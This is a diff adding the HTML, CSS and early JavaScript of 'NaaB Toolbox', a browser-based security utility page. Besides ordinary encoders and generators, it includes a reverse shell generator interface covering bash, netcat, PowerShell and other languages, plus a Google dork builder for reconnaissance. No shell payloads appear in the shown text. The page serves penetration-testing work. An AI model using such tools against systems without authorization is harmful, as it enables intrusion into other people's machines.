+.uuid-output.empty { color: var(--text-dim); font-style: italic; font-weight: 400; font-size: 13px; }
+
+/* Timestamp Converter */
+.ts-row { display: flex; align-items: center; gap: 10px; margin-bottom: 10px; flex-wrap: wrap; }
+.ts-row .label { font-size: 12px; color: var(--text-dim); font-weight: 600; min-width: 90px; flex-shrink: 0; }
+.ts-row .val { font-family: ui-monospace, monospace; font-size: 13px; word-break: break-all; }
+.ts-now-display { background: var(--code-bg); border: 1px solid var(--border); border-radius: 8px; padding: 12px 14px; margin-bottom: 14px; }
+.ts-now-display .ts-big { font-family: ui-monospace, monospace; font-size: 22px; font-weight: 700; color: var(--accent); }
+.ts-now-display .ts-sub { font-size: 12px; color: var(--text-dim); margin-top: 4px; }
+
+/* Panel entrance */
+.panel.active > .card { animation: cardIn .3s ease; }
+@keyframes cardIn { from { opacity: 0; transform: translateY(8px); } to { opacity: 1; transform: none; } }
+
+/* Light theme tweaks */
+[data-theme="light"] .ethical { border-color: rgba(239,68,68,0.4); }
+[data-theme="light"] .cat-menu li.active { background: rgba(25,118,255,0.08); }
+[data-theme="light"] .cat-menu { box-shadow: none; }
+[data-theme="light"] select {
+  background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='12' height='12' viewBox='0 0 12 12' fill='none' stroke='%23666' stroke-width='2' stroke-linecap='round' stroke-linejoin='round'%3E%3Cpath d='M3 4.5 L6 7.5 L9 4.5'/%3E%3C/svg%3E");
+}
+[data-theme="light"] .tab-select {
+  background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='12' height='12' viewBox='0 0 12 12' fill='none' stroke='%23666' stroke-width='2' stroke-linecap='round' stroke-linejoin='round'%3E%3Cpath d='M3 4.5 L6 7.5 L9 4.5'/%3E%3C/svg%3E");
+}
+
+@media (max-width: 700px) {
+  .tool-search { max-width: 100%; flex-basis: 100%; }
+  .search-hint { display: none; }
+}
+
+@media (prefers-reduced-motion: reduce) {
+  *, *::before, *::after {
+    animation-duration: 0.01ms !important;
+    animation-iteration-count: 1 !important;
+    transition-duration: 0.01ms !important;
+    scroll-behavior: auto !important;
+  }
+}
+</style>
+</head>
+<body>
+<a href="#main-content" class="skip-link">Skip to main content</a>
+<!-- ===================== TOP BAR (full width) ===================== -->
+<header class="topbar">
+  <button class="hamburger" id="hamburger" type="button" aria-label="Toggle navigation menu" aria-expanded="false" aria-controls="sidebar">
+    <svg width="20" height="20" viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><path d="M3 5h14M3 10h14M3 15h14"/></svg>
+  </button>
+  <div class="brand">
+      <div class="logo">N</div>
+      <div>
+        <h1>NaaB Toolbox</h1>
+        <p class="sub">Client-side security testing utilities</p>
+      </div>
+    </div>
+    <div class="tool-search" id="toolSearchWrap" role="search">
+      <svg class="search-icon" width="14" height="14" viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><circle cx="7" cy="7" r="5"/><path d="M11 11l3 3"/></svg>
+      <input type="text" id="toolSearch" placeholder="Search tools..." autocomplete="off" spellcheck="false" aria-label="Search tools">
+      <span class="search-hint">Ctrl+K / ⌘K</span>
+      <div class="search-results" id="searchResults"></div>
+    </div>
+    <div class="topbar-right">
+      <button class="theme-toggle" id="themeToggle" title="Toggle theme" aria-pressed="false" aria-label="Toggle dark and light theme">
+        <span class="dot" id="themeDot"></span>
+        <span id="themeLabel">Dark</span>
+      </button>
+    </div>
+  </header>
+
+<div class="page">
+  <!-- ===================== SIDEBAR (tool navigation) ===================== -->
+  <aside class="sidebar" id="sidebar">
+    <div class="sidebar-title">Tools</div>
+    <nav class="catnav" id="catnav" aria-label="Tools">
+    <div class="cat" data-cat="crypto">
+      <button class="cat-btn" type="button" aria-haspopup="menu" aria-expanded="false">
+        <span class="cat-label">Crypto &amp; Encoding</span>
+        <span class="cat-count">3</span>
+        <svg class="cat-caret" width="10" height="10" viewBox="0 0 10 10" aria-hidden="true"><path d="M2 3.5 L5 6.5 L8 3.5" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"/></svg>
+      </button>
+      <ul class="cat-menu" role="menu">
+        <li role="menuitem" tabindex="0" data-tab="encoder">Encoder / Decoder</li>
+        <li role="menuitem" tabindex="0" data-tab="hash">Hash Generator</li>
+        <li role="menuitem" tabindex="0" data-tab="aes">AES Encrypt / Decrypt</li>
+      </ul>
+    </div>
+    <div class="cat" data-cat="sec">
+      <button class="cat-btn" type="button" aria-haspopup="menu" aria-expanded="false">
+        <span class="cat-label">Security &amp; Pentest</span>
+        <span class="cat-count">3</span>
+        <svg class="cat-caret" width="10" height="10" viewBox="0 0 10 10" aria-hidden="true"><path d="M2 3.5 L5 6.5 L8 3.5" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"/></svg>
+      </button>
+      <ul class="cat-menu" role="menu">
+        <li role="menuitem" tabindex="0" data-tab="revshell">Reverse Shell</li>
+        <li role="menuitem" tabindex="0" data-tab="dork">Google Dork Builder</li>
+        <li role="menuitem" tabindex="0" data-tab="jwt">JWT Debugger</li>
+      </ul>
+    </div>
+    <div class="cat" data-cat="net">
+      <button class="cat-btn" type="button" aria-haspopup="menu" aria-expanded="false">
+        <span class="cat-label">Network</span>
+        <span class="cat-count">2</span>
+        <svg class="cat-caret" width="10" height="10" viewBox="0 0 10 10" aria-hidden="true"><path d="M2 3.5 L5 6.5 L8 3.5" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"/></svg>
+      </button>
+      <ul class="cat-menu" role="menu">
+        <li role="menuitem" tabindex="0" data-tab="ipdns">IP / DNS Lookup</li>
+        <li role="menuitem" tabindex="0" data-tab="cidr">Subnet / CIDR</li>
+      </ul>
+    </div>
+    <div class="cat" data-cat="code">
+      <button class="cat-btn" type="button" aria-haspopup="menu" aria-expanded="false">
+        <span class="cat-label">Code &amp; Data</span>
+        <span class="cat-count">2</span>
+        <svg class="cat-caret" width="10" height="10" viewBox="0 0 10 10" aria-hidden="true"><path d="M2 3.5 L5 6.5 L8 3.5" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"/></svg>
+      </button>
+      <ul class="cat-menu" role="menu">
+        <li role="menuitem" tabindex="0" data-tab="json">JSON Parser</li>
+        <li role="menuitem" tabindex="0" data-tab="ts">Unix Timestamp Converter</li>
+      </ul>
+    </div>
+    <div class="cat" data-cat="gen">
+      <button class="cat-btn" type="button" aria-haspopup="menu" aria-expanded="false">
+        <span class="cat-label">Generators</span>
+        <span class="cat-count">2</span>
+        <svg class="cat-caret" width="10" height="10" viewBox="0 0 10 10" aria-hidden="true"><path d="M2 3.5 L5 6.5 L8 3.5" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"/></svg>
+      </button>
+      <ul class="cat-menu" role="menu">
+        <li role="menuitem" tabindex="0" data-tab="pwgen">Password Generator</li>
+        <li role="menuitem" tabindex="0" data-tab="uuid">UUID Generator</li>
+      </ul>
+    </div>
+    </nav>
+    <select class="tab-select" id="tabSelect" aria-label="Select tool">
+      <optgroup label="Crypto & Encoding">
+        <option value="encoder">Encoder / Decoder</option>
+        <option value="hash">Hash Generator</option>
+        <option value="aes">AES Encrypt / Decrypt</option>
+      </optgroup>
+      <optgroup label="Security & Pentest">
+        <option value="revshell">Reverse Shell</option>
+        <option value="dork">Google Dork Builder</option>
+        <option value="jwt">JWT Debugger</option>
+      </optgroup>
+      <optgroup label="Network">
+        <option value="ipdns">IP / DNS Lookup</option>
+        <option value="cidr">Subnet / CIDR</option>
+      </optgroup>
+      <optgroup label="Code & Data">
+        <option value="json">JSON Parser</option>
+        <option value="ts">Unix Timestamp Converter</option>
+      </optgroup>
+      <optgroup label="Generators">
+        <option value="pwgen">Password Generator</option>
+        <option value="uuid">UUID Generator</option>
+      </optgroup>
+    </select>
+  </aside>
+
+  <!-- ===================== MAIN CONTENT ===================== -->
+  <main class="content" id="main-content" tabindex="-1">
+    <!-- ===================== ETHICAL BANNER ===================== -->
+    <div class="ethical" id="ethicalBanner">
+      <strong>⚠ Ethical Use:</strong>
+      <span>For authorized security testing and educational purposes only. Misuse of these tools is illegal and unethical.</span>
+      <button class="ethical-close" id="ethicalClose" type="button" aria-label="Dismiss notice" title="Dismiss">×</button>
+    </div>
+
+    <!-- ===================== 1. ENCODER / DECODER ===================== -->
+    <section class="panel active" id="panel-encoder">
+    <div class="card">
+      <h2>Encoder / Decoder</h2>
+      <p class="desc">Encode and decode between Base64, URL, Hex, HTML entities, ROT13, Binary, Octal, and Decimal.</p>
+
+      <label class="field">
+        <span>Input</span>
+        <textarea id="encInput" placeholder="Enter text to encode or decode..."></textarea>
+      </label>
+
+      <div class="enc-controls">
+        <label class="field enc-format-field">
+          <span>Format</span>
+          <select id="encFormat">
+            <option value="b64">Base64</option>
+            <option value="url">URL</option>
+            <option value="hex">Hex</option>
+            <option value="html">HTML entities</option>
+            <option value="rot13">ROT13</option>
+            <option value="bin">Binary</option>
+            <option value="oct">Octal</option>
+            <option value="dec">Decimal</option>
+          </select>
+        </label>
+        <div class="enc-actions">
+          <button class="btn primary" id="encEncode">Encode</button>
+          <button class="btn primary" id="encDecode">Decode</button>
+        </div>
+      </div>
+
+      <div class="btn-row">
+        <button class="btn ghost" id="encSwap">⇅ Swap Input/Output</button>
+        <label class="switch"><input type="checkbox" id="encLive"><span class="track"></span>Live mode (re-apply on input change)</label>
+      </div>
+
+      <label class="field">
+        <span>Output</span>
+        <div class="output empty" id="encOutput">Output will appear here.</div>
+      </label>
+      <button class="btn" id="encCopy">Copy Output</button>
+    </div>
+  </section>
+
+  <!-- ===================== 2. HASH GENERATOR ===================== -->
+  <section class="panel" id="panel-hash">
+    <div class="card">
+      <h2>Hash Generator</h2>
+      <p class="desc">Generate cryptographic hashes using the Web Crypto API. MD5 uses an inline implementation.</p>
+
+      <label class="field">
+        <span>Input text</span>
+        <textarea id="hashInput" placeholder="Text to hash..."></textarea>
+      </label>
+      <label class="field">
+        <span>HMAC key (optional — enables HMAC mode)</span>
+        <input type="text" id="hmacKey" placeholder="Leave empty for plain hashes">
+      </label>
+
+      <label class="field">
+        <span>Or hash a file (drag &amp; drop / browse)</span>
+        <div id="hashDropZone" style="border:2px dashed var(--border); border-radius:8px; padding:18px; text-align:center; cursor:pointer; transition:border-color .15s,background .15s; color:var(--text-dim); font-size:13px;">
+          Drop a file here or click to browse
+          <input type="file" id="hashFileInput" style="display:none;">
+        </div>
+      </label>
+
+      <div class="btn-row">
+        <button class="btn primary" id="hashGenBtn">Generate Hashes</button>
+        <button class="btn" id="hashClear">Clear</button>
+      </div>
+
+      <div id="hashResults">
+        <div class="hash-row"><span class="label">MD5</span><span class="val muted" id="h-md5">—</span><button class="btn copy" data-copy="h-md5">Copy</button></div>
+        <div class="hash-row"><span class="label">SHA-1</span><span class="val muted" id="h-sha1">—</span><button class="btn copy" data-copy="h-sha1">Copy</button></div>
+        <div class="hash-row"><span class="label">SHA-256</span><span class="val muted" id="h-sha256">—</span><button class="btn copy" data-copy="h-sha256">Copy</button></div>
+        <div class="hash-row"><span class="label">SHA-512</span><span class="val muted" id="h-sha512">—</span><button class="btn copy" data-copy="h-sha512">Copy</button></div>
+        <div class="hash-row"><span class="label">SHA3-256</span><span class="val muted" id="h-sha3_256">—</span><button class="btn copy" data-copy="h-sha3_256">Copy</button></div>
+        <div class="hash-row"><span class="label">SHA3-512</span><span class="val muted" id="h-sha3_512">—</span><button class="btn copy" data-copy="h-sha3_512">Copy</button></div>
+      </div>
+    </div>
+
+    <div class="card">
+      <h2>Compare Hashes</h2>
+      <p class="desc">Check whether two hash values match.</p>
+      <div class="grid-2">
+        <label class="field"><span>Hash A</span><input type="text" id="cmpA" placeholder="hash A"></label>
+        <label class="field"><span>Hash B</span><input type="text" id="cmpB" placeholder="hash B"></label>
+      </div>
+      <button class="btn primary" id="cmpBtn">Compare</button>
+      <div id="cmpResult" style="margin-top:10px; font-weight:600;"></div>
+    </div>
+  </section>
+
+  <!-- ===================== 3. JWT DEBUGGER ===================== -->
+  <section class="panel" id="panel-jwt">
+    <div class="card">
+      <h2>JWT Debugger</h2>
+      <p class="desc">Decodes the header and payload of a JWT. Signature is shown but not cryptographically verified.</p>
+      <label class="field">
+        <span>Paste JWT token</span>
+        <textarea id="jwtInput" placeholder="eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9..."></textarea>
+      </label>
+      <div class="btn-row">
+        <button class="btn primary" id="jwtDecodeBtn">Decode</button>
+        <button class="btn" id="jwtClear">Clear</button>
+        <span id="jwtStatus"></span>
+      </div>
+
+      <div class="jwt-section">
+        <h3>Header <button class="btn ghost" style="padding:2px 8px; font-size:11px;" id="jwtCopyHeader">Copy</button></h3>
+        <div class="jwt-part" id="jwtHeader">—</div>
+      </div>
+      <div class="jwt-section">
+        <h3>Payload <button class="btn ghost" style="padding:2px 8px; font-size:11px;" id="jwtCopyPayload">Copy</button></h3>
+        <div class="jwt-part" id="jwtPayload">—</div>
+      </div>
+      <div class="jwt-section">
+        <h3>Signature</h3>
+        <div class="jwt-part" id="jwtSig">—</div>
+      </div>
+      <div class="jwt-section">
+        <h3>Header Claims</h3>
+        <div class="jwt-meta" id="jwtHeaderClaims"><span class="muted">Header claims appear here after decoding.</span></div>
+      </div>
+      <div class="jwt-section">
+        <h3>Token Claims</h3>
+        <div class="jwt-meta" id="jwtTokenClaims"><span class="muted">Issued At, Not Before, and Expiry appear here after decoding.</span></div>
+      </div>
+      <div class="jwt-section">
+        <h3>Algorithm Warning</h3>
+        <div class="jwt-meta" id="jwtAlgWarning"><span class="muted">Algorithm warnings appear here after decoding.</span></div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ===================== 4. REVERSE SHELL GENERATOR ===================== -->
+  <section class="panel" id="panel-revshell">
+    <div class="card">
+      <h2>Reverse Shell Generator</h2>
+      <p class="desc">Generate common reverse shell one-liners. Replace IP and port with your listener's details.</p>
+      <div class="grid-3">
+        <label class="field"><span>Language</span>
+          <select id="rsLang">
+            <option value="bash">Bash</option>
+            <option value="python">Python</option>
+            <option value="php">PHP</option>
+            <option value="powershell">PowerShell</option>
+            <option value="netcat">Netcat</option>
+            <option value="ruby">Ruby</option>
+            <option value="perl">Perl</option>
+            <option value="nodejs">Node.js</option>
+            <option value="java">Java</option>
+            <option value="lua">Lua</option>
+            <option value="socat">Socat</option>
+            <option value="busybox">BusyBox</option>
+            <option value="openssl">OpenSSL</option>
+            <option value="golang">Golang</option>
+            <option value="zsh">zsh</option>
+            <option value="mkfifo">mkfifo + nc</option>
+          </select>
+        </label>
+        <label class="field"><span>IP Address</span><input type="text" id="rsIp" placeholder="10.0.0.1" value="10.0.0.1"></label>
+        <label class="field"><span>Port</span><input type="text" id="rsPort" placeholder="4444" value="4444"></label>
+      </div>
+      <button class="btn primary" id="rsGen">Generate</button>
+      <div style="margin-top:14px;">
+        <span class="muted" style="font-size:12px;">Generated command</span>
+        <div class="output" id="rsOutput" style="margin-top:6px;">—</div>
+      </div>
+      <div class="btn-row" style="margin-top:10px;">
+        <button class="btn" id="rsCopy">Copy Command</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- ===================== 5. IP / DNS LOOKUP ===================== -->
+  <section class="panel" id="panel-ipdns">
+    <div class="card">
+      <h2>IP / DNS Lookup</h2>
+      <p class="desc">Looks up geolocation for IPs (ip-api.com) and DNS records for domains (dns.google over HTTPS). Runs client-side via fetch.</p>
+      <label class="field">
+        <span>IP address or domain</span>
+        <input type="text" id="lookupInput" placeholder="e.g. 8.8.8.8 or example.com">
+      </label>
+      <div class="btn-row">
+        <button class="btn primary" id="lookupBtn">Lookup</button>
+        <button class="btn" id="lookupMyIp">My Public IP</button>
+      </div>
+      <div id="lookupStatus" style="margin-bottom:10px;"></div>
+      <div id="lookupResults"></div>
+      <button class="btn" id="lookupCopy" style="margin-top:10px; display:none;">Copy Results</button>
+    </div>
+  </section>
+
+  <!-- ===================== 6. GOOGLE DORK BUILDER ===================== -->
+  <section class="panel" id="panel-dork">
+    <div class="card">
+      <h2>Google Dork Builder</h2>
+      <p class="desc">Build advanced Google search queries (dorks) for reconnaissance. Click a library entry to load it.</p>
+      <div class="dork-layout">
+        <aside class="dork-sidebar">
+          <label class="field" style="margin-bottom:10px;"><span>Search library</span>
+            <input type="text" id="dorkSearch" placeholder="Filter library...">
+          </label>
+          <div id="dorkLibrary"></div>
+        </aside>
+        <div class="dork-main">
+          <div class="grid-2">
+            <label class="field"><span>site:</span><input type="text" id="dorkSite" placeholder="example.com or .gov"></label>
+            <label class="field"><span>intitle:</span><input type="text" id="dorkIntitle" placeholder="index of"></label>
+            <label class="field"><span>inurl:</span><input type="text" id="dorkInurl" placeholder="admin"></label>
+            <label class="field"><span>intext:</span><input type="text" id="dorkIntext" placeholder="confidential"></label>
+            <label class="field"><span>filetype:</span><input type="text" id="dorkFiletype" placeholder="pdf, docx, xlsx"></label>
+            <label class="field"><span>Keyword / Phrase</span><input type="text" id="dorkKeyword" placeholder='annual report "Q2 2026"'></label>
+          </div>
+          <label class="field" style="margin-top:12px;"><span>Free-form Dork</span>
+            <textarea id="dorkFreeform" placeholder="Type or edit the complete query here..."></textarea>
+          </label>
+          <div class="dork-preview">
+            <div class="dlabel">Live Preview</div>
+            <div class="dvalue" id="dorkPreview">(empty query)</div>
+          </div>
+          <div class="btn-row">
+            <button class="btn primary" id="dorkSearchBtn">Search on Google</button>
+            <button class="btn" id="dorkCopyBtn">Copy Dork</button>
+            <button class="btn ghost" id="dorkClearBtn">Clear</button>
+          </div>
+          <div class="dork-note"><strong>Educational use only.</strong> Use generated queries only on systems you own or have explicit permission to test.</div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ===================== 7. AES ENCRYPT / DECRYPT ===================== -->
+  <section class="panel" id="panel-aes">
+    <div class="card">
+      <h2>AES Encrypt / Decrypt</h2>
+      <p class="desc">Symmetric AES-256-GCM encryption via the Web Crypto API. Output is Base64 containing salt + IV + ciphertext + auth tag. Keep the passphrase safe — there is no recovery.</p>
+      <div class="grid-2">
+        <label class="field"><span>Mode</span>
+          <select id="aesMode">
+            <option value="encrypt">Encrypt</option>
+            <option value="decrypt">Decrypt</option>
+          </select>
+        </label>
+        <label class="field"><span>Passphrase</span><input type="password" id="aesPass" placeholder="Shared secret" autocomplete="off"></label>
+      </div>
+      <label class="field"><span>Input</span>
+        <textarea id="aesInput" placeholder="Plaintext (encrypt) or Base64 ciphertext (decrypt)..."></textarea>
+      </label>
+      <div class="btn-row">
+        <button class="btn primary" id="aesGo">Run</button>
+        <button class="btn" id="aesClear">Clear</button>
+        <span id="aesStatus"></span>
+      </div>
+      <label class="field"><span>Output</span>
+        <div class="output empty" id="aesOutput">Output will appear here.</div>
+      </label>
+      <button class="btn" id="aesCopy">Copy Output</button>
+    </div>
+  </section>
+
+  <!-- ===================== 8. JSON PARSER ===================== -->
+  <section class="panel" id="panel-json">
+    <div class="card">
+      <h2>JSON Parser</h2>
+      <p class="desc">Format, validate, and inspect JSON with a syntax-highlighted view and a collapsible tree. Click a tree node to highlight its region in the formatted output.</p>
+
+      <div class="grid-2">
+        <label class="field"><span>Input</span>
+          <textarea id="jsonInput" placeholder="Paste raw JSON here..." style="width:100%; height:240px; resize:vertical; box-sizing:border-box;"></textarea>
+        </label>
+        <label class="field"><span>Output</span>
+          <div class="output" id="jsonOutput" style="height:240px; white-space:pre-wrap; overflow-wrap:anywhere; overflow:auto; box-sizing:border-box;"></div>
+        </label>
+      </div>
+
+      <div class="btn-row">
+        <button class="btn primary" id="jsonParse">Format / Parse</button>
+        <button class="btn" id="jsonMinify">Minify</button>
+        <button class="btn" id="jsonCopy">Copy</button>
+        <button class="btn ghost" id="jsonClear">Clear</button>
+        <span id="jsonStatus"></span>
+      </div>
+
+      <div class="btn-row" style="margin-top:6px;">
+        <span class="muted" style="font-size:12px; align-self:center;">View:</span>
+        <button class="btn json-view active" data-jview="formatted">Formatted</button>
+        <button class="btn json-view" data-jview="tree">Tree</button>
+      </div>
+
+      <div id="jsonFormatted" class="output" style="white-space:pre-wrap; overflow-wrap:anywhere; max-height:480px; overflow:auto;"></div>
+      <div id="jsonTree" class="output" style="display:none; max-height:480px; overflow:auto;"></div>
+    </div>
+  </section>
+
+  <!-- ===================== 9. SUBNET / CIDR CALCULATOR ===================== -->
+  <section class="panel" id="panel-cidr">
+    <div class="card">
+      <h2>Subnet / CIDR Calculator</h2>
+      <p class="desc">Compute network address, broadcast, mask, wildcard, host range, and address count from any IPv4 CIDR notation. Optionally split a network into smaller subnets.</p>
+
+      <div class="grid-2">
+        <label class="field">
+          <span>CIDR / IP &amp; Prefix</span>
+          <input type="text" id="cidrInput" placeholder="192.168.1.0/24" value="192.168.1.0/24">
+        </label>
+        <label class="field">
+          <span>Split into /prefix (optional)</span>
+          <input type="text" id="cidrSplit" placeholder="e.g. 26 to split into /26 subnets">
+        </label>
+      </div>
+
+      <div class="btn-row">
+        <button class="btn primary" id="cidrCalc">Calculate</button>
+        <button class="btn" id="cidrClear">Clear</button>
+        <button class="btn" id="cidrCopy">Copy Results</button>
+        <span id="cidrStatus"></span>
+      </div>
+
+      <div id="cidrResults"></div>
+      <div id="cidrSubnets" style="margin-top:14px;"></div>
+    </div>
+  </section>
+
+  <!-- ===================== 10. PASSWORD GENERATOR ===================== -->
+  <section class="panel" id="panel-pwgen">
+    <div class="card">
+      <h2>Password Generator</h2>
+      <p class="desc">Generate cryptographically secure passwords using crypto.getRandomValues(). Adjust length and character sets, then copy the result.</p>
+
+      <div class="pw-len-row">
+        <span class="muted" style="font-size:13px; font-weight:600;">Length</span>
+        <input type="range" id="pwLength" min="4" max="128" value="16">
+        <span class="pw-len-val" id="pwLenVal">16</span>
+      </div>
+
+      <div class="pw-opts">
+        <label class="switch"><input type="checkbox" id="pwUpper" checked><span class="track"></span>Uppercase (A-Z)</label>
+        <label class="switch"><input type="checkbox" id="pwLower" checked><span class="track"></span>Lowercase (a-z)</label>
+        <label class="switch"><input type="checkbox" id="pwNumbers" checked><span class="track"></span>Numbers (0-9)</label>
+        <label class="switch"><input type="checkbox" id="pwSymbols" checked><span class="track"></span>Symbols (!@#...)</label>
+        <label class="switch"><input type="checkbox" id="pwExcludeSimilar"><span class="track"></span>Exclude similar (1, l, I, 0, O)</label>
+      </div>
+
+      <div class="btn-row">
+        <button class="btn primary" id="pwGenerate">Generate</button>
+        <button class="btn" id="pwCopy">Copy</button>
+      </div>
+
+      <label class="field" style="margin-top:14px;">
+        <span>Generated password</span>
+        <div class="pw-output empty" id="pwOutput">Click Generate to create a password.</div>
+      </label>
+
+      <div style="margin-top:8px;">
+        <div class="entropy-bar"><div class="entropy-fill" id="pwEntropyFill" style="width:0%;"></div></div>
+        <span class="entropy-label" id="pwEntropyLabel">—</span>
+        <span class="muted" style="font-size:12px; margin-left:8px;" id="pwEntropyBits"></span>
+      </div>
+    </div>
+  </section>
+
+  <!-- ===================== 11. UUID GENERATOR ===================== -->
+  <section class="panel" id="panel-uuid">
+    <div class="card">
+      <h2>UUID Generator</h2>
+      <p class="desc">Generate RFC 9562 compliant UUIDs. Version 4 is fully random; version 7 is time-ordered using a 48-bit Unix millisecond timestamp plus 74 random bits.</p>
+
+      <div class="grid-2">
+        <label class="field"><span>Version</span>
+          <select id="uuidVer">
+            <option value="v4">v4 — Random</option>
+            <option value="v7">v7 — Time-ordered</option>
+          </select>
+        </label>
+        <label class="field"><span>Quantity</span>
+          <div class="num-stepper" role="group" aria-label="Quantity">
+            <button type="button" class="num-step-btn left" data-step="-1" aria-label="Decrease quantity">−</button>
+            <input type="number" id="uuidCount" min="1" max="100" value="1" aria-label="Quantity">
+            <button type="button" class="num-step-btn right" data-step="1" aria-label="Increase quantity">+</button>
+          </div>
+        </label>
+      </div>
+
+      <div class="btn-row">
+        <button class="btn primary" id="uuidGenerate">Generate</button>
+        <button class="btn" id="uuidCopy">Copy</button>
+      </div>
+
+      <label class="field" style="margin-top:14px;">
+        <span>Generated UUIDs</span>
+        <div class="uuid-output empty" id="uuidOutput">Click Generate to create UUIDs.</div>
+      </label>
+    </div>
+  </section>
+
+  <!-- ===================== 12. UNIX TIMESTAMP CONVERTER ===================== -->
+  <section class="panel" id="panel-ts">
+    <div class="card">
+      <h2>Unix Timestamp Converter</h2>
+      <p class="desc">Convert between Unix timestamps (seconds) and human-readable dates. All conversions update live as you type.</p>
+
+      <div class="ts-now-display">
+        <div class="ts-big" id="tsNow">—</div>
+        <div class="ts-sub" id="tsNowSub">Current Unix timestamp (seconds)</div>
+      </div>
+
+      <div class="btn-row" style="margin-bottom:18px;">
+        <button class="btn" id="tsNowBtn">Now</button>
+        <button class="btn" id="tsCopy">Copy Timestamp</button>
+      </div>
+
+      <label class="field">
+        <span>Unix timestamp (seconds)</span>
+        <input type="number" id="tsUnixInput" placeholder="e.g. 1700000000">
+      </label>
+      <div style="margin-bottom:16px;">
+        <div class="ts-row"><span class="label">UTC</span><span class="val" id="tsUtc">—</span></div>
+        <div class="ts-row"><span class="label">Local time</span><span class="val" id="tsLocal">—</span></div>
+        <div class="ts-row"><span class="label">ISO 8601</span><span class="val" id="tsIso">—</span></div>
+      </div>
+
+      <label class="field">
+        <span>Date &amp; time</span>
+        <input type="datetime-local" id="tsDateInput">
+      </label>
+      <div class="ts-row"><span class="label">Unix timestamp</span><span class="val" id="tsFromdate">—</span></div>
+    </div>
+  </section>
+
+  </main>
+</div>
+
+<!-- ===================== FOOTER ===================== -->
+<footer>
+  <div class="footer-inner">
+    <div class="footer-col">
+      <div class="footer-brand">
+        <div class="logo">N</div>
+        <span>NaaB Toolbox</span>
+      </div>
+      <p class="footer-desc">Client-side security testing utilities. Runs entirely in your browser — no data leaves your device except public IP/DNS API queries.</p>
+    </div>
+    <div class="footer-col">
+      <h4>Tools</h4>
+      <a href="#encoder">Encoder / Decoder</a>
+      <a href="#hash">Hash Generator</a>
+      <a href="#jwt">JWT Debugger</a>
+      <a href="#cidr">Subnet / CIDR</a>
+    </div>
+    <div class="footer-col">
+      <h4>Resources</h4>
+      <a href="#">Privacy Policy</a>
+      <a href="#">Terms of Use</a>
+      <a href="#">Contact</a>
+      <a href="#">Disclaimer</a>
+    </div>
+    <div class="footer-col">
+      <h4>Connect</h4>
+      <div class="footer-social">
+        <a href="#" aria-label="GitHub">GitHub</a>
+        <a href="#" aria-label="Twitter">Twitter</a>
+        <a href="#" aria-label="LinkedIn">LinkedIn</a>
+      </div>
+    </div>
+  </div>
+  <div class="footer-bottom">
+    <p>&copy; 2026 NaaB Tech. All rights reserved.</p>
+    <p>For authorized security testing and educational purposes only — misuse of these tools is illegal and unethical.</p>
+  </div>
+</footer>
+
+<div class="sidebar-overlay" id="sidebarOverlay"></div>
+<div class="toast" id="toast">Copied!</div>
+
+<script>
+/* ============================================================
+   UTILITIES
+   ============================================================ */
+
+const $ = (id) => document.getElementById(id);
+document.querySelectorAll('textarea').forEach(t => { t.spellcheck = false; t.autocapitalize = 'off'; });
+
+// Escape HTML special characters — used across all tools to safely insert untrusted text into the DOM.
+function escapeHtml(s) {
+  return String(s).replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+}
+
+// Toast feedback
+function toast(msg) {
+  const t = $('toast');
+  t.textContent = msg;
+  t.classList.add('show');
+  clearTimeout(toast._t);
+  toast._t = setTimeout(() => t.classList.remove('show'), 1500);
+}
+
+// Copy text to clipboard with fallback
+async function copyText(text) {
+  try {
+    await navigator.clipboard.writeText(text);
+    return true;
+  } catch {
+    // Fallback using a temporary textarea
+    const ta = document.createElement('textarea');
+    ta.value = text; document.body.appendChild(ta); ta.select();
+    let ok = false;
+    try { ok = document.execCommand('copy'); } catch {}
+    document.body.removeChild(ta);
+    return ok;
+  }
+}
+
+// UTF-8 safe base64
+function b64encode(str) {
+  const bytes = new TextEncoder().encode(str);
+  let bin = '';
+  for (let i = 0; i < bytes.length; i++) bin += String.fromCharCode(bytes[i]);
+  return btoa(bin);
+}
+function b64decode(str) {
+  try {
+    const bin = atob(str.trim());
+    const bytes = new Uint8Array(bin.length);
+    for (let i = 0; i < bin.length; i++) bytes[i] = bin.charCodeAt(i);
+    return new TextDecoder().decode(bytes);
+  } catch { throw new Error('Invalid Base64'); }
+}
+
+// Convert string to UTF-8 binary string (each char 0-255) — replaces deprecated unescape(encodeURIComponent())
+function strToUtf8BinStr(str) {
+  const bytes = new TextEncoder().encode(str);
+  let bin = '';
+  for (let i = 0; i < bytes.length; i++) bin += String.fromCharCode(bytes[i]);
+  return bin;
+}
+
+// Base64URL decode (for JWT) — returns a UTF-8 string
+function b64urlDecode(str) {
+  let s = str.replace(/-/g, '+').replace(/_/g, '/');
+  while (s.length % 4) s += '=';
+  const bin = atob(s);
+  const bytes = new Uint8Array(bin.length);
+  for (let i = 0; i < bin.length; i++) bytes[i] = bin.charCodeAt(i);
+  return new TextDecoder().decode(bytes);
+}
+
+/* ============================================================
+   THEME
+   ============================================================ */
+let themeTransitioning = false;
+function applyTheme(theme, origin) {
+  const root = document.documentElement;
+  const apply = () => {
+    root.setAttribute('data-theme', theme);
+    $('themeLabel').textContent = theme === 'light' ? 'Light' : 'Dark';
+    $('themeToggle').title = theme === 'light' ? 'Switch to dark theme' : 'Switch to light theme';
+    $('themeToggle').setAttribute('aria-pressed', String(theme === 'light'));
+    localStorage.setItem('psak-theme', theme);
+  };
+  if (origin && document.startViewTransition && !themeTransitioning) {
+    themeTransitioning = true;
